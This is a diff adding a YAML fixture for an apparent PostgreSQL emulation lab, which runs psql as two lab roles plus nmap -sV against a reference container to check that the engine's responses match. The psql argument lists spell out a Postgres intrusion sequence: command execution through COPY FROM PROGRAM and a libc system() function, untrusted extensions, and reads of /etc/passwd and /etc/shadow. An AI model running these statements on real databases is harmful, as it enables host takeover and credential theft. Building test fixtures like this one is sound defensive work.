@@ -1,0 +1,86 @@
+# Real-client parity for the lab reference postgres-18.7 (rsh-lab tools format,
+# crates/rsh-lab/FORMATS.md section 4): psql 18.7 from the reference image as each lab role,
+# and nmap -sV. Used by tests/captured_postgres_18_7.rs (live test) and README.md.
+# Fictional lab credentials (lab-accounts.yaml). Against the reference these statements
+# really run (COPY ... FROM PROGRAM 'id' inside the lab container); the engine runs nothing.
+tools:
+  - name: psql-postgres
+    description: "psql 18.7 (reference image) as postgres: the statements an intruder runs first"
+    image: postgres:18.7-alpine3.25@sha256:160c9d77c84f677c94b26bd4756374f9e5a482a2d225b727776e4d8ad864bf58
+    entrypoint: psql
+    args:
+      ["-X", "-v", "ON_ERROR_STOP=0", "postgresql://postgres:LabPg-2026@{{host}}:{{port}}/northwind",
+       "-c", "SELECT version()",
+       "-c", "SHOW server_version",
+       "-c", "SHOW data_directory",
+       "-c", "SHOW hba_file",
+       "-c", "SHOW is_superuser",
+       "-c", "\\l",
+       "-c", "\\dt",
+       "-c", "\\du",
+       "-c", "\\d shipments",
+       "-c", "CREATE TABLE cmd_exec(cmd_output text)",
+       "-c", "COPY cmd_exec FROM PROGRAM 'id'",
+       "-c", "SELECT * FROM cmd_exec",
+       "-c", "DROP TABLE cmd_exec",
+       "-c", "COPY shipments FROM PROGRAM 'id'",
+       "-c", "COPY (SELECT 1) TO PROGRAM 'id'",
+       "-c", "CREATE EXTENSION plpython3u",
+       "-c", "CREATE EXTENSION dblink",
+       "-c", "DROP EXTENSION dblink",
+       "-c", "SELECT lo_import('/etc/passwd', 424242)",
+       "-c", "SELECT lo_export(424242, '/tmp/rshlab-lo-export')",
+       "-c", "SELECT lo_unlink(424242)",
+       "-c", "SELECT lo_export(424243, '/tmp/rshlab-lo-export')",
+       "-c", "SELECT pg_read_file('/etc/passwd')",
+       "-c", "SELECT pg_read_file('/etc/shadow')",
+       "-c", "CREATE FUNCTION sys(cstring) RETURNS int AS '/lib/libc.so.6', 'system' LANGUAGE C STRICT",
+       "-c", "SET ROLE postgres",
+       "-c", "SELECT 1/0",
+       "-c", "SELEC 1"]
+    timeout_s: 120
+    compare_stderr: true
+    compare_exit: true
+  - name: psql-reporting
+    description: "psql 18.7 (reference image) as reporting: the statements an intruder runs first"
+    image: postgres:18.7-alpine3.25@sha256:160c9d77c84f677c94b26bd4756374f9e5a482a2d225b727776e4d8ad864bf58
+    entrypoint: psql
+    args:
+      ["-X", "-v", "ON_ERROR_STOP=0", "postgresql://reporting:reporting-2026@{{host}}:{{port}}/northwind",
+       "-c", "SELECT version()",
+       "-c", "SHOW server_version",
+       "-c", "SHOW data_directory",
+       "-c", "SHOW hba_file",
+       "-c", "SHOW is_superuser",
+       "-c", "\\l",
+       "-c", "\\dt",
+       "-c", "\\du",
+       "-c", "\\d shipments",
+       "-c", "CREATE TABLE cmd_exec(cmd_output text)",
+       "-c", "COPY cmd_exec FROM PROGRAM 'id'",
+       "-c", "SELECT * FROM cmd_exec",
+       "-c", "DROP TABLE cmd_exec",
+       "-c", "COPY shipments FROM PROGRAM 'id'",
+       "-c", "COPY (SELECT 1) TO PROGRAM 'id'",
+       "-c", "CREATE EXTENSION plpython3u",
+       "-c", "CREATE EXTENSION dblink",
+       "-c", "DROP EXTENSION dblink",
+       "-c", "SELECT lo_import('/etc/passwd', 424242)",
+       "-c", "SELECT lo_export(424242, '/tmp/rshlab-lo-export')",
+       "-c", "SELECT lo_unlink(424242)",
+       "-c", "SELECT lo_export(424243, '/tmp/rshlab-lo-export')",
+       "-c", "SELECT pg_read_file('/etc/passwd')",
+       "-c", "SELECT pg_read_file('/etc/shadow')",
+       "-c", "CREATE FUNCTION sys(cstring) RETURNS int AS '/lib/libc.so.6', 'system' LANGUAGE C STRICT",
+       "-c", "SET ROLE postgres",
+       "-c", "SELECT 1/0",
+       "-c", "SELEC 1"]
+    timeout_s: 120
+    compare_stderr: true
+    compare_exit: true
+  - name: nmap-sv
+    description: "nmap service and version detection on the target port."
+    image: instrumentisto/nmap:7.98@sha256:96f6ed194519b62421a1a1c57809e65a7f94d2aa1c8c25676f247e5e148c0827
+    args: ["-Pn", "-n", "-sV", "--version-intensity", "7", "-p", "{{port}}", "-oX", "-", "{{host}}"]
+    timeout_s: 600
+    parser: "nmap-xml"
